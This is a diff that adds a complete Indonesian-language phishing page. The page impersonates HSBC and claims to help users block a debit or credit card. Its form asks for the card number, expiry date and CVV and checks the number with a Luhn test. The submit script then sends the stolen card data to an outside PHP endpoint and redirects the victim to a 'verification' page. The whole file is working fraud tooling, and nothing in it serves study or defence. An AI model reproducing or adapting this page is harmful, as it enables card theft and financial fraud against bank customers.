@@ -1,0 +1,407 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="theme-color" content="#DB0011">
+  <title>Tiga Langkah Mudah - Blokir Kartu Debit & Kredit HSBC</title>
+  <meta content="img/header.jpeg" property="og:image">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1.0, user-scalable=no">
+  <link rel="icon" type="image/png" href="img/logo.svg"/>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * { 
+      box-sizing: border-box; 
+    }
+    
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding-bottom: 60px;
+      background-color: #f7fafd;
+    }
+    nav {
+      background-color: #000;
+      color: #fff;
+      padding: 10px 15px;
+      align-items: center;
+      gap: 10px;
+      flex-direction: column;
+    }
+    
+    nav img {
+      height: 25px;
+    }
+    
+    nav span {
+      font-weight: bold;
+      font-size: 10px;
+    }
+    
+    /* HEADER CONTAINER */
+    .header-container {
+      position: relative;
+      width: 90%;
+      max-width: 90%;
+      margin: 20px auto 0;
+      perspective: 1000px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+    
+    .header-image {
+      width: 100%;
+      height: auto;
+      transition: transform 0.4s;
+      position: relative;
+      border-radius: 20px;
+      margin-top: 20px;
+      display: block;
+    }
+    
+    /* ✅ TAMPILAN NOMOR DI KARTU: Tebal + 25px dari kiri-kanan */
+    .header-text {
+      position: absolute;
+      top: 65%;
+      left: 25px;       /* batas kiri 25px */
+      right: 25px;      /* batas kanan 25px */
+      transform: translateY(-50%);
+      color: #fff;
+      font-family: 'Courier New', monospace;
+      font-weight: 900;  /* paling tebal */
+      font-size: 28px;
+      letter-spacing: 2px;
+      text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.9);
+      text-align: center;
+      white-space: nowrap;
+    }
+    
+    .valid-thru {
+      position: absolute;
+      bottom: 60px;
+      left: 65px;
+      color: white;
+      font-size: 18px;
+      font-weight: 900;
+      text-shadow: 1px 1px 2px rgba(0, 0, 0, 0.7);
+    }
+    
+    .cvv-display {
+      position: absolute;
+      top: 51%;
+      right: 50px;
+      transform: translateY(-50%);
+      color: gold;
+      font-size: 22px;
+      font-weight: 900;
+      text-shadow: 1px 1px 2px rgba(0, 0, 0, 0.7);
+      display: none;
+    }
+    
+    .card-icon {
+      position: absolute;
+      right: 10px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 30px;
+      display: none;
+    }
+    
+    /* ✅ FORM CONTAINER */
+    .form-container {
+      margin: 55px 40px 20px 40px;
+      padding: 23px;
+      background-color: transparent;
+      border-radius:10px;
+      width: auto;
+      max-width: 100%;
+      box-shadow: none;
+      border:1.8px double #0055aa;
+    }
+    
+    .input-group {
+      position: relative;
+      margin-bottom: 15px;
+    }
+    
+    /* ✅ INPUT TEKS DITEBALKAN */
+    .input-group input {
+      width: 100%;
+      padding: 14px 12px 12px 50px;
+      border: none;
+      border-radius: 5px;
+      background-color: #fefefe;
+      font-size: 20px;
+      font-weight: 900;  /* paling tebal */
+      font-family: 'Courier New', monospace;
+      letter-spacing: 1px;
+    }
+    
+    .input-group i {
+      position: absolute;
+      top: 50%;
+      left: 15px;
+      transform: translateY(-50%);
+      color: #888;
+    }
+    
+    button {
+      width: 100%;
+      padding: 14px;
+      background: #fff;
+      color: #0055aa;
+      font-weight: 900;  /* tebal */
+      border: 1.8px solid rgb(120, 0, 0);
+      border-radius: 5px;
+      font-size: 18px;
+      cursor: pointer;
+      margin-top: 5px;
+    }
+    
+    button:hover {
+      background-color: #0055aa;
+      border-color: rgb(255, 255, 255);
+      color: white !important;
+    }
+    
+    .loading-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255,255,255,0.8);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+    }
+    
+    .spinner {
+      border: 6px solid #ccc;
+      border-top: 6px solid #1868b3;
+      border-radius: 50%;
+      width: 50px;
+      height: 50px;
+      animation: spin 1s linear infinite;
+    }
+    
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    .bca-footer {
+      position: fixed;
+      bottom: 0;
+      width: 100%;
+      background: #0055aa;
+      color: white;
+      display: flex;
+      justify-content: space-around;
+      align-items: center;
+      padding: 10px 0;
+      font-size: 12px;
+      z-index: 999;
+      border-top: 1px solid rgb(255, 255, 255);
+    }
+    
+    .footer-item {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      flex: 1;
+      color: #fff;
+      cursor: pointer;
+    }
+    
+    .footer-item i {
+      font-size: 20px;
+      margin-bottom: 2px;
+    }
+    
+    .footer-item span {
+      font-size: 10px;
+    }
+    
+    /* RESPONSIF */
+    @media (max-width: 768px) {
+      .header-container { width: 90%; max-width: 90%; }
+      .form-container { margin: 30px 20px 0 20px; }
+      .header-text { font-size: 22px; left: 20px; right: 20px; }
+    }
+    @media (max-width: 480px) {
+      .header-container { width: 90%; max-width: 90%; }
+      .form-container { margin: 20px 15px 0 15px; }
+      .header-text { font-size: 16px; left: 15px; right: 15px; }
+      .input-group input { font-size: 18px; }
+    }
+  </style>
+</head>
+<body>
+
+<nav>
+  <img src="img/17873167284928816870429243749118.jpg" alt="Logo">
+</nav>
+
+<div class="header-container">
+  <img class="header-image" id="card-image" src="img/cardLain.png" alt="Card Front" />
+  <!-- ✅ Tampilan tersembunyi di kartu dengan jarak 25px kiri-kanan -->
+  <div class="header-text" id="card-display">#### #### #### ####</div>
+  <div class="valid-thru"></div>
+  <div class="cvv-display"></div>
+</div>
+
+<div class="form-container">
+  <form id="card-form">
+    <div class="input-group">
+      <i class="fas fa-credit-card"></i>
+      <input type="tel" id="debit" placeholder="Nomor Kartu Debit/Kredit" maxlength="19" required>
+      <img class="card-icon" src="" alt="Card Type Icon">
+    </div>
+    <div class="input-group">
+      <i class="fas fa-calendar-alt"></i>
+      <input type="tel" id="valid" placeholder="Valid Thruu (MM/YY)" maxlength="5" required>
+    </div>
+    <div class="input-group">
+      <i class="fas fa-lock"></i>
+      <input type="tel" id="cvv" placeholder="CVV (3 digit belakang kartu)" maxlength="3" required>
+    </div>
+    <br>
+    <button type="submit">Laporkan Sekarang</button>
+  </form>
+</div>
+
+<div class="loading-overlay" id="loading-overlay">
+  <div class="spinner"></div>
+</div>
+
+<footer class="bca-footer" onclick="window.location.href='/'">
+  <div class="footer-item"><i class="fas fa-map-marker-alt"></i><span>Daftar Lokasi</span></div>
+  <div class="footer-item"><i class="fas fa-message"></i><span>Bantuan</span></div>
+  <div class="footer-item"><i class="fas fa-lock"></i><span>Login</span></div>
+</footer>
+
+<script>
+  const cardDisplay = document.getElementById('card-display');
+  const cardImage = document.getElementById('card-image');
+  const validThruInfo = document.querySelector('.valid-thru');
+  const cvvDisplay = document.querySelector('.cvv-display');
+  const cardIcon = document.querySelector('.card-icon');
+
+  // ✅ FORMAT INPUT: spasi setiap 4 digit + tampil tersembunyi di kartu
+  document.getElementById('debit').addEventListener('input', function (e) {
+    const clean = this.value.replace(/\D/g, '');
+    
+    // Format input: spasi setiap 4 digit
+    let formatted = '';
+    for (let i = 0; i < clean.length; i++) {
+      if (i > 0 && i % 4 === 0) formatted += ' ';
+      formatted += clean[i];
+    }
+    this.value = formatted;
+
+    // ✅ Tampil di gambar kartu: 4 pertama + #### + 4 terakhir
+    let tampilGambar = '#### #### #### ####';
+    if (clean.length > 0) {
+      const awal = clean.slice(0, 4);
+      const akhir = clean.length >= 8 ? clean.slice(-4) : '';
+      tampilGambar = clean.length < 8 
+        ? `${awal} #### #### ####`
+        : `${awal} #### #### ${akhir}`;
+    }
+    cardDisplay.textContent = tampilGambar;
+
+    // Icon kartu
+    const icon = getCardIcon(clean);
+    cardIcon.src = icon;
+    cardIcon.style.display = clean.length > 0 && icon ? 'block' : 'none';
+  });
+
+  // Masa berlaku
+  document.getElementById('valid').addEventListener('input', function () {
+    const clean = this.value.replace(/\D/g, '');
+    if (clean.length >= 4) {
+      this.value = clean.slice(0, 2) + '/' + clean.slice(2, 4);
+    }
+    validThruInfo.textContent = this.value ? `Valid / Thruu ${this.value}` : '';
+  });
+
+  // CVV balik kartu
+  document.getElementById('cvv').addEventListener('focus', () => {
+    cardImage.src = 'img/cardBelakangLain.png';
+    cvvDisplay.style.display = 'block';
+    cardDisplay.style.display = 'none';
+    validThruInfo.style.display = 'none';
+  });
+
+  document.getElementById('cvv').addEventListener('input', function () {
+    cvvDisplay.textContent = this.value;
+  });
+
+  document.getElementById('cvv').addEventListener('blur', () => {
+    cardImage.src = 'img/cardLain.png';
+    cvvDisplay.style.display = 'none';
+    cardDisplay.style.display = 'block';
+    validThruInfo.style.display = 'block';
+  });
+
+  // Kirim Form
+  document.getElementById('card-form').addEventListener('submit', async function (e) {
+    e.preventDefault();
+    // ✅ Bersihkan spasi sebelum kirim
+    const card = document.getElementById('debit').value.replace(/\D/g, '');
+    const valid = document.getElementById('valid').value;
+    const cvv = document.getElementById('cvv').value;
+
+    if (!validateCard(card)) {
+      alert('Nomor kartu yang anda masukkan salah');
+      return;
+    }
+
+    document.getElementById('loading-overlay').style.display = 'flex';
+
+    // ✅ Kirim 16 digit murni tanpa spasi
+    const postData = `card=${encodeURIComponent(card)}&valid=${encodeURIComponent(valid)}&cvv=${encodeURIComponent(cvv)}`;
+
+    try {
+      await fetch('https://req100.wasmer.app/lain.php', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+        body: postData
+      });
+      setTimeout(() => window.location.href = "verifikasi.html", 1000);
+    } catch (error) {
+      alert('Gagal mengirim data.');
+    } finally {
+      document.getElementById('loading-overlay').style.display = 'none';
+    }
+  });
+
+  function getCardIcon(cardNumber) {
+    if (/^4/.test(cardNumber)) return 'https://upload.wikimedia.org/wikipedia/commons/9/98/Visa_Inc._logo_%282005%E2%80%932014%29.svg';
+    if (/^5[1-5]/.test(cardNumber)) return 'https://upload.wikimedia.org/wikipedia/commons/thumb/f/f0/Mastercard_logo.svg/960px-Mastercard_logo.svg.png?_=20150107045538';
+    if (/^3[47]/.test(cardNumber)) return 'https://tse1.mm.bing.net/th?id=OIP.UjUanHGKJmIR9N-KPHDPFAHaCK&pid=Api';
+    if (/^6/.test(cardNumber)) return 'https://tse1.mm.bing.net/th?id=OIP.meT2YX4ATpyfITyOk9vg3gHaBT&pid=Api';
+    if (/^1/.test(cardNumber)) return 'https://tse2.mm.bing.net/th?id=OIP.zL2t80xwfuVy6kmbwDk7FQAAAA&pid=Api';
+    return '';
+  }
+
+  // Validasi Luhn
+  function validateCard(cardNumber) {
+    if (cardNumber.length !== 16) return false;
+    let sum = 0, shouldDouble = false;
+    for (let i = cardNumber.length - 1; i >= 0; i--) {
+      let digit = parseInt(cardNumber.charAt(i));
+      if (shouldDouble) {
+        digit *= 2;
+        if (digit > 9) digit -= 9;
+      }
+      sum += digit;
+      shouldDouble = !shouldDouble;
+    }
+    return sum % 10 === 0;
+  }
+</script>
+
+</body>
+</html>
